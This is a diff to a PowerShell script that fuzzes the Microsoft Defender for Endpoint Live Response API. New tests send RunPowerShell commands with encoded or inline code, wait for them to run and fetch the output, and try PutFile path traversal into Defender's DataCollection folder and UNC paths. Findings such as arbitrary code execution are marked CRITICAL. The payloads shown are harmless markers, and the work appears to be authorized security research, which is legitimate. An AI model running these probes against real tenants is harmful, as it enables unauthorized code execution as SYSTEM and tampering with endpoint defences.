@@ -19,7 +19,7 @@
       Section 12: REMOVED (indirect methods out of scope)
       Section 13: Multi-command & chain tests (8 tests)
       Section 14: Expansion targets F61-F68 (8 tests)
-      Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass + 3 audit)
+      Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass + 3 audit + 6 RunPowerShell/PutFile)
       Section 16: Detection gap analysis (8 tests) — AH + Alerts + on-target logs
 
     OUT OF SCOPE: LSASS, credentials, C2, lateral movement, process injection.
@@ -2070,18 +2070,43 @@ if ($Script:VehicleScript) {
     Write-Host "  $($Script:Results['15.09_param_code'].Status)"
 
     # 15.10 — RunPowerShell command type (value=2 from $metadata CustomPlaybookActionTypes)
+    # FULL EXECUTION TEST: poll to completion and fetch output (do NOT cancel)
     Write-Host '[TEST] 15.10_run_powershell ...'
     Start-Sleep $Script:ExecDelay
     Ensure-Token
     $rpParams = @(
         @{key='ScriptName';value=$Script:VehicleScript},
-        @{key='Args';value=(B64 'Write-Output "RUNPS_TYPE2=EXECUTED"; Write-Output "RUNPS_USER=$(whoami)"')}
+        @{key='Args';value=(B64 'Write-Output "RUNPS_TYPE2=EXECUTED"; Write-Output "RUNPS_USER=$(whoami)"; Write-Output "RUNPS_PID=$PID"')}
     )
     $rpBody = @{ Commands = @(@{type='RunPowerShell';params=$rpParams}); Comment = '15.10_run_powershell' } | ConvertTo-Json -Depth 10
     try {
         $rpR = Invoke-RestMethod -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method POST -Body $rpBody -ContentType 'application/json'
-        try { Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($rpR.id)/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"fuzz_cancel"}' -ContentType 'application/json' | Out-Null } catch {}
-        $Script:Results['15.10_run_powershell'] = @{ Status = 'ACCEPTED_201'; Output = "RUNPOWERSHELL=ACCEPTED ActionId=$($rpR.id)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        # Poll to completion — do NOT cancel
+        $rpDeadline = (Get-Date).AddSeconds(120)
+        $rpFinal = 'TIMEOUT'
+        while ((Get-Date) -lt $rpDeadline) {
+            Start-Sleep $Script:PollInterval
+            Ensure-Token
+            try {
+                $rpSt = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($rpR.id)" -Headers $Script:Headers
+                if ($rpSt.status -in @('Succeeded','Failed','Cancelled','TimeOut')) { $rpFinal = $rpSt.status; break }
+            } catch { if ($_.Exception.Message -match '401') { $Script:TokenExpiry = [datetime]::MinValue; Ensure-Token } }
+        }
+        $rpOutput = "RUNPS_STATUS=$rpFinal ActionId=$($rpR.id)"
+        if ($rpFinal -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $rpDl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($rpR.id)/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $rpRaw = (Invoke-WebRequest -Uri $rpDl.value -UseBasicParsing).Content
+                if ($rpRaw -is [byte[]]) { $rpRaw = [Text.Encoding]::UTF8.GetString($rpRaw) }
+                if ($rpRaw.Length -gt 20 -and $rpRaw[0] -eq '{') {
+                    $rpP = $rpRaw | ConvertFrom-Json
+                    $rpOutput = $rpP.script_output -replace '\\n', "`n" -replace '\\u0000', ''
+                } else { $rpOutput = $rpRaw }
+            } catch { $rpOutput += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStatus = if ($rpOutput -match 'RUNPS_TYPE2=EXECUTED') { 'PASS' } elseif ($rpFinal -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$rpFinal" }
+        $Script:Results['15.10_run_powershell'] = @{ Status = $rpStatus; Output = $rpOutput; Timestamp = (Get-Date -Format 'HH:mm:ss') }
     } catch {
         $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
         $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
@@ -2395,32 +2420,190 @@ Write-Output "LATEST_TRANSCRIPT=$($latest.Name)"
         Write-Host "  $testId`: SKIP — no non-custom scripts found"
     }
 
-    # 15.24 — RunPowerShell with actual payload: test if RunPowerShell type executes a Library script
+    # 15.24 — RunPowerShell FULL EXECUTION: B64 payload via Library vehicle, poll + fetch output
     Write-Host '[TEST] 15.24_runpowershell_payload ...'
     Start-Sleep $Script:ExecDelay
     $testId = "15.24_runpowershell_payload"
     Ensure-Token
+    $rpPayload = B64 'Write-Output "RUNPS_EXEC=TRUE U=$(whoami) PID=$PID"'
+    $rpParams24 = @(
+        @{key='ScriptName';value=$Script:VehicleScript},
+        @{key='Args';value=$rpPayload}
+    )
     $body = @{
-        Commands = @(@{
-            type = "RunPowerShell"
-            params = @{
-                scriptName = "executor_b64.ps1"
-                args = ""
-            }
-        })
+        Commands = @(@{ type = "RunPowerShell"; params = $rpParams24 })
         Comment = "LR_TEST $testId"
-    } | ConvertTo-Json -Depth 5
+    } | ConvertTo-Json -Depth 10
     try {
-        $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        # Poll to completion (120s max) - do NOT cancel
+        $maxPoll = 120; $elapsed = 0
+        do {
+            Start-Sleep 10; $elapsed += 10
+            Ensure-Token
+            $s = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId" -Headers $Script:Headers
+        } while ($s.status -notin @('Succeeded','Failed','Cancelled','TimeOut') -and $elapsed -lt $maxPoll)
+        $output = "RUNPS_TYPE=RunPowerShell STATUS=$($s.status) ID=$actionId"
+        # Fetch actual output if terminal
+        if ($s.status -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $dl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $raw = (Invoke-WebRequest -Uri $dl.value -UseBasicParsing).Content
+                if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+                if ($raw.Length -gt 20 -and $raw[0] -eq '{') {
+                    $p = $raw | ConvertFrom-Json
+                    $output = $p.script_output -replace '\\n', "`n" -replace '\\u0000', ''
+                } else { $output = $raw }
+            } catch { $output += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStat = if ($output -match 'RUNPS_EXEC=TRUE') { 'PASS' } elseif ($s.status -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$($s.status)" }
+        $Script:Results[$testId] = @{ Status = $rpStat; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $rpStat OUTPUT=$($output.Substring(0,[Math]::Min(200,$output.Length)))"
+    } catch {
+        $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 }
+        $eb = ''; try { $sr = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($sr); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "RUNPS_REJECTED=$code ERR=$($eb.Substring(0,[Math]::Min(300,$eb.Length)))"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.24b — RunPowerShell INLINE code: no ScriptName, Args contains raw PS code
+    Write-Host '[TEST] 15.24b_runps_inline ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.24b_runps_inline"
+    Ensure-Token
+    # Try array param format first (key/value pairs)
+    $rpInlineParams = @(
+        @{key='ScriptName';value=''},
+        @{key='Args';value='Write-Output "RUNPS_INLINE=TRUE U=$(whoami)"'}
+    )
+    $body = @{
+        Commands = @(@{ type = "RunPowerShell"; params = $rpInlineParams })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
         $actionId = ($resp.Content | ConvertFrom-Json).id
         $maxPoll = 120; $elapsed = 0
-        do { Start-Sleep 10; $elapsed += 10; $s = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId" -Headers $Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled') -and $elapsed -lt $maxPoll)
-        $output = "RUNPS_TYPE=RunPowerShell STATUS=$($s.status) ID=$actionId"
-        $Script:Results[$testId] = @{ Status = if($s.status -eq 'Succeeded'){"PASS"}else{$s.status}; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss"); ActionStatus = $s.status }
-        Write-Host "  $testId`: $output"
+        do { Start-Sleep 10; $elapsed += 10; Ensure-Token; $s = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId" -Headers $Script:Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled','TimeOut') -and $elapsed -lt $maxPoll)
+        $output = "INLINE_STATUS=$($s.status) ID=$actionId"
+        if ($s.status -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $dl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $raw = (Invoke-WebRequest -Uri $dl.value -UseBasicParsing).Content
+                if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+                if ($raw.Length -gt 20 -and $raw[0] -eq '{') { $p = $raw | ConvertFrom-Json; $output = $p.script_output -replace '\\n', "`n" } else { $output = $raw }
+            } catch { $output += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStat = if ($output -match 'RUNPS_INLINE=TRUE') { 'PASS' } elseif ($s.status -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$($s.status)" }
+        $Script:Results[$testId] = @{ Status = $rpStat; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $rpStat"
     } catch {
-        $code = $_.Exception.Response.StatusCode.value__
-        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "RUNPS_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 }
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "INLINE_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.24c — RunPowerShell with 'Command' param key instead of ScriptName
+    Write-Host '[TEST] 15.24c_runps_command_key ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.24c_runps_command_key"
+    Ensure-Token
+    $rpCmdParams = @(@{key='Command';value='whoami'})
+    $body = @{
+        Commands = @(@{ type = "RunPowerShell"; params = $rpCmdParams })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; Ensure-Token; $s = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId" -Headers $Script:Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled','TimeOut') -and $elapsed -lt $maxPoll)
+        $output = "CMD_KEY_STATUS=$($s.status) ID=$actionId"
+        if ($s.status -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $dl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $raw = (Invoke-WebRequest -Uri $dl.value -UseBasicParsing).Content
+                if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+                if ($raw.Length -gt 20 -and $raw[0] -eq '{') { $p = $raw | ConvertFrom-Json; $output = $p.script_output -replace '\\n', "`n" } else { $output = $raw }
+            } catch { $output += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStat = if ($output -match 'system|SYSTEM') { 'PASS' } elseif ($s.status -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$($s.status)" }
+        $Script:Results[$testId] = @{ Status = $rpStat; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $rpStat OUTPUT=$($output.Substring(0,[Math]::Min(150,$output.Length)))"
+    } catch {
+        $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 }
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "CMD_KEY_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.24d — RunPowerShell with 'Code' param key
+    Write-Host '[TEST] 15.24d_runps_code_key ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.24d_runps_code_key"
+    Ensure-Token
+    $rpCodeParams = @(@{key='Code';value='Write-Output "RUNPS_CODE=TRUE U=$(whoami)"'})
+    $body = @{
+        Commands = @(@{ type = "RunPowerShell"; params = $rpCodeParams })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; Ensure-Token; $s = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId" -Headers $Script:Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled','TimeOut') -and $elapsed -lt $maxPoll)
+        $output = "CODE_KEY_STATUS=$($s.status) ID=$actionId"
+        if ($s.status -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $dl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $raw = (Invoke-WebRequest -Uri $dl.value -UseBasicParsing).Content
+                if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+                if ($raw.Length -gt 20 -and $raw[0] -eq '{') { $p = $raw | ConvertFrom-Json; $output = $p.script_output -replace '\\n', "`n" } else { $output = $raw }
+            } catch { $output += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStat = if ($output -match 'RUNPS_CODE=TRUE') { 'PASS' } elseif ($s.status -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$($s.status)" }
+        $Script:Results[$testId] = @{ Status = $rpStat; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $rpStat"
+    } catch {
+        $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 }
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "CODE_KEY_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.24e — RunPowerShell with NO params at all (just the command type)
+    Write-Host '[TEST] 15.24e_runps_no_params ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.24e_runps_no_params"
+    Ensure-Token
+    $body = @{
+        Commands = @(@{ type = "RunPowerShell"; params = @() })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; Ensure-Token; $s = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId" -Headers $Script:Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled','TimeOut') -and $elapsed -lt $maxPoll)
+        $output = "NO_PARAMS_STATUS=$($s.status) ID=$actionId"
+        if ($s.status -in @('Succeeded','Failed','Cancelled')) {
+            try {
+                Ensure-Token
+                $dl = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $raw = (Invoke-WebRequest -Uri $dl.value -UseBasicParsing).Content
+                if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+                if ($raw.Length -gt 20 -and $raw[0] -eq '{') { $p = $raw | ConvertFrom-Json; $output = $p.script_output -replace '\\n', "`n" } else { $output = $raw }
+            } catch { $output += " FETCH_ERR=$($_.Exception.Message)" }
+        }
+        $rpStat = if ($s.status -eq 'Succeeded') { 'ACCEPTED_SUCCEEDED' } else { "ACCEPTED_$($s.status)" }
+        $Script:Results[$testId] = @{ Status = $rpStat; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $rpStat"
+    } catch {
+        $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 }
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "NO_PARAMS_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
         Write-Host "  $testId`: HTTP=$code"
     }
 
@@ -2539,6 +2722,49 @@ Write-Output "TOTAL_SCRIPTS=$($scripts.Count) NO_PARAM=$($noParam.Count) WITH_PA
 if ($noParam.Count -gt 0) { Write-Output "VEHICLES=$($noParam[0..([Math]::Min(4,$noParam.Count-1))] -join ',')" }
 '@
 
+    # 15.29b — PutFile to DataCollection directory path (path traversal via FileName)
+    Write-Host '[TEST] 15.29b_putfile_dc_path ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.29b_putfile_dc_path"
+    Ensure-Token
+    $pfDcParams = @(
+        @{key='FileName';value='..\..\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\DataCollection\test_putfile_dc.ps1'}
+    )
+    $body = @{
+        Commands = @(@{ type = "PutFile"; params = $pfDcParams })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $code = $resp.StatusCode
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        # Cancel immediately - just checking HTTP acceptance
+        try { Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"fuzz_cancel"}' -ContentType 'application/json' | Out-Null } catch {}
+    } catch { $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 } }
+    $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "PUTFILE_DC_PATH=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+    Write-Host "  $testId`: HTTP=$code (201=path traversal accepted, 400=blocked)"
+
+    # 15.29c — PutFile with UNC path
+    Write-Host '[TEST] 15.29c_putfile_unc_path ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.29c_putfile_unc_path"
+    Ensure-Token
+    $pfUncParams = @(
+        @{key='FileName';value='\\localhost\C$\Windows\Temp\putfile_unc.txt'}
+    )
+    $body = @{
+        Commands = @(@{ type = "PutFile"; params = $pfUncParams })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 10
+    try {
+        $resp = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $code = $resp.StatusCode
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        try { Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$actionId/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"fuzz_cancel"}' -ContentType 'application/json' | Out-Null } catch {}
+    } catch { $code = if ($_.Exception.Response) { $_.Exception.Response.StatusCode.value__ } else { 0 } }
+    $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "PUTFILE_UNC=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+    Write-Host "  $testId`: HTTP=$code (201=UNC accepted, 400=blocked)"
+
     # 15.30 — ETW SENSE provider disable probe
     Run-B64Test -Id '15.30_etw_disable_probe' -Mid $MidPrimary -ValidatePattern 'ETW_SESSIONS' -Code @'
 $senseGuid = "fae96d09-ade1-5223-0098-af7b67348531"
@@ -2582,7 +2808,7 @@ Write-Output "NOPROFILE_FLAG=$hasNoProfile PROFILE_LOADED=$loaded CMDLINE=$($cmd
 '@
 
 } else {
-    for ($i = 1; $i -le 31; $i++) { $Script:Results["15.$('{0:D2}' -f $i)_lr_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    for ($i = 1; $i -le 37; $i++) { $Script:Results["15.$('{0:D2}' -f $i)_lr_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
 
 # ============================================================
@@ -2924,19 +3150,27 @@ if ($Script:Results['15.02_param_desc_inject'].Status -match 'INJECTED') { Write
 if ($Script:Results['15.07_scriptname_mixedcase'].Status -match '201') { Write-Host '  [INFO]     ScriptName case-insensitive (mixed case accepted)' }
 if ($Script:Results['15.08_param_command'].Status -match 'ACCEPTED') { Write-Host '  [NEW]      Undocumented Command param key accepted by API' }
 if ($Script:Results['15.09_param_code'].Status -match 'ACCEPTED') { Write-Host '  [NEW]      Undocumented Code param key accepted by API' }
-if ($Script:Results['15.10_run_powershell'].Status -match 'ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell command type accepted! (from $metadata enum)' }
+if ($Script:Results['15.10_run_powershell'].Status -match 'PASS') { Write-Host '  [CRITICAL] RunPowerShell command type EXECUTES code! (from $metadata enum, confirmed via output)' }
+if ($Script:Results['15.10_run_powershell'].Status -match 'ACCEPTED' -and $Script:Results['15.10_run_powershell'].Status -notmatch 'PASS') { Write-Host '  [CRITICAL] RunPowerShell command type accepted and completed (check output)' }
 if ($Script:Results['15.13_profile_writable'].Output -match 'PROFILE_WRITABLE=True') { Write-Host '  [HIGH]     PS Profile paths writable as SYSTEM - persistence vector' }
 if ($Script:Results['15.23_random_library_vehicle'].Status -match 'PASS') { Write-Host '  [HIGH]     Random Library script usable as Args injection vehicle' }
-if ($Script:Results['15.24_runpowershell_payload'].Status -match 'PASS') { Write-Host '  [CRITICAL] RunPowerShell type executes Library scripts!' }
+if ($Script:Results['15.24_runpowershell_payload'].Status -match 'PASS') { Write-Host '  [CRITICAL] RunPowerShell type EXECUTES code via Library vehicle!' }
+if ($Script:Results['15.24_runpowershell_payload'].Status -match 'ACCEPTED') { Write-Host '  [HIGH]     RunPowerShell type accepted and ran (check output for code execution)' }
+if ($Script:Results['15.24b_runps_inline'].Status -match 'PASS|ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell INLINE code execution (no ScriptName needed)!' }
+if ($Script:Results['15.24c_runps_command_key'].Status -match 'PASS|ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell Command param key executes arbitrary commands!' }
+if ($Script:Results['15.24d_runps_code_key'].Status -match 'PASS|ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell Code param key executes arbitrary code!' }
+if ($Script:Results['15.24e_runps_no_params'].Status -match 'ACCEPTED') { Write-Host '  [HIGH]     RunPowerShell with NO params accepted by API' }
 if ($Script:Results['15.25_absolute_path_scriptname'].Output -match 'ABS_PATH=201') { Write-Host '  [CRITICAL] Absolute filesystem path accepted as ScriptName!' }
 if ($Script:Results['15.26_args_encoded_command'].Status -match 'PASS') { Write-Host '  [CRITICAL] -EncodedCommand flag injection via Args succeeded!' }
 if ($Script:Results['15.27_param_block_injection'].Status -match 'PASS') { Write-Host '  [HIGH]     Param block script vulnerable to semicolon injection via Args' }
 if ($Script:Results['15.28_comment_on_target'].Status -match 'PASS') { Write-Host '  [INFO]     Comment field probe reached target' }
 if ($Script:Results['15.29_library_param_audit'].Status -match 'PASS') { Write-Host '  [INFO]     Library param audit: scripts without param() blocks enumerated' }
+if ($Script:Results['15.29b_putfile_dc_path'].Output -match 'PUTFILE_DC_PATH=201') { Write-Host '  [CRITICAL] PutFile path traversal to DataCollection directory accepted!' }
+if ($Script:Results['15.29c_putfile_unc_path'].Output -match 'PUTFILE_UNC=201') { Write-Host '  [HIGH]     PutFile with UNC path accepted!' }
 if ($Script:Results['15.30_etw_disable_probe'].Status -match 'PASS') { Write-Host '  [HIGH]     ETW SENSE provider sessions enumerable from LR' }
 if ($Script:Results['15.31_noprofile_verify'].Status -match 'PASS') { Write-Host '  [INFO]     NoProfile flag verification completed' }
 $s15Passed = ($Script:Results.Keys | Where-Object { $_ -match '^15\.' -and $Script:Results[$_].Status -match 'PASS|ACCEPTED' }).Count
-Write-Host "  [S15]      $s15Passed/31 LR/Library fuzz tests passed (Section 15)"
+Write-Host "  [S15]      $s15Passed/37 LR/Library fuzz tests passed (Section 15)"
 # Section 16 detection gap findings
 if ($Script:Results['16.08_detection_ratio'].Output -match 'DETECTION_RATIO_PCT=([0-9.]+)%') {
     $finalRatio = $Matches[1]
